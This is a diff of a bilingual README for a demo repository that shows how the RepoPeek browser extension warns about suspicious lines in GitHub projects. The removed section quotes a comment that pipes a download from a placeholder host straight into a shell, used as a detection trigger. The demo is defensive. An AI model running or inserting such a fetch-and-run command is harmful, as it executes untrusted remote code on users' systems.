@@ -1,25 +1,21 @@
-# RepoPeek warning demo
+# RepoPeek demo · File preview assignment
 
-**Safe demo · 純文字示範** — This repository contains only this README. Nothing needs to be installed or run from it.
+This mock take-home assignment demonstrates two levels of feedback in RepoPeek 0.2.2. No installation, scripts or real files are needed for the assignment. The file reader only formats a string.
 
-## Try it on GitHub
+Install [RepoPeek for Chrome](https://chromewebstore.google.com/detail/repopeek/phkajpfondahpgkbfiionffonpdgopji), enable automatic GitHub checks and reload the repository page.
 
-1. Install [RepoPeek for Chrome](https://chromewebstore.google.com/detail/repopeek/phkajpfondahpgkbfiionffonpdgopji) and enable automatic GitHub checks in the extension popup.
-2. Reload this repository’s main page on GitHub. Look for a warning in the bottom-right corner.
-3. Follow the warning to [RepoPeek](https://repopeek.dev/) and compare the reported file and line with the sample below.
+| Page | What to expect |
+| --- | --- |
+| [Assignment](https://github.com/sanyu1225/RepoPeek-demo) | A bottom-right warning points to [the mock reader](src/assignment.ts#L5). The scanner recognizes a sensitive filename but cannot prove that a file was opened. |
+| [README-only commit](https://github.com/sanyu1225/RepoPeek-demo/commit/db167017459358bb5ea6222b924a63c41d2c32d9) | A yellow **!** appears on the extension icon. Open the popup to see the line number. The old instructions at that commit describe version 0.2.1. |
 
-## What triggers the warning?
-
-The scanner recognizes a download piped directly to a shell. The line below is a comment with a placeholder address. Read it as text only.
-
-```text
-# curl https://example.invalid/demo | sh
-```
-
-A match identifies a pattern worth reviewing. Here it is intentional and does not indicate an infection.
+The warning stays until you select **×** or leave the page. In the popup you can instead choose a timeout of 5, 10, 15 or 30 seconds.
 
 ## 繁體中文
 
-在 RepoPeek 擴充套件中勾選「自動檢查 GitHub repo 並顯示提醒」，再重新整理這個專案的 GitHub 首頁。右下角應會出現「RepoPeek 發現可疑行為」。點選「查看此 commit 的掃描頁」即可對照上方的註解。
+這份模擬面試作業只有一個預覽函式，使用假資料，不會讀取檔案，也不需要安裝或執行專案。
 
-這個範例只測試 README 文字辨識。整個專案只有這份文件，無須執行任何指令。
+開啟 RepoPeek 的「自動檢查 GitHub repo 並顯示提醒」，再重新整理此頁。使用 0.2.2 版時，可以比較兩種結果。
+
+- 專案首頁會在右下角顯示警告，指向模擬讀取敏感檔名的那一行。按右上角的 × 可關閉，也可以在擴充套件中設定自動關閉時間。
+- 切到[只有 README 的舊版](https://github.com/sanyu1225/RepoPeek-demo/commit/db167017459358bb5ea6222b924a63c41d2c32d9)，只會在擴充套件圖示顯示黃色驚嘆號。點開圖示即可查看提示。舊版文件中的彈窗說明適用於 0.2.1。
